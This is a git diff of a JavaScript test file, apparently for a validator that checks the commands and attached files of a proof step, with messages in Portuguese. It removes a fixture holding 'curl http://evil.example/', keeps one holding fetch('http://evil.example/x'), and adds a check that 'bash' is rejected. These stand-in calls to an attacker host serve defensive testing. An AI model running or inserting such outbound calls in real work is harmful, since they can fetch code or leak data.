@@ -96,17 +96,12 @@ test('preparation variables, files and proof files are checked too', () => {
     }),
     /a\.sh/,
   )
-  assert.match(
-    problems(step('bash run.sh'), {
-      arquivos: [{ nome: 'run.sh', conteudo: 'curl http://evil.example/' }],
-    }),
-    /fora do escopo/,
-  )
+  assert.match(problems(step('bash run.sh')), /bash não é permitido/)
   assert.match(
     problems(step('node poc.js'), {
       arquivos: [{ nome: 'poc.js', conteudo: "fetch('http://evil.example/x')" }],
     }),
-    /cálculo local/,
+    /qa-calc/,
   )
 })
 
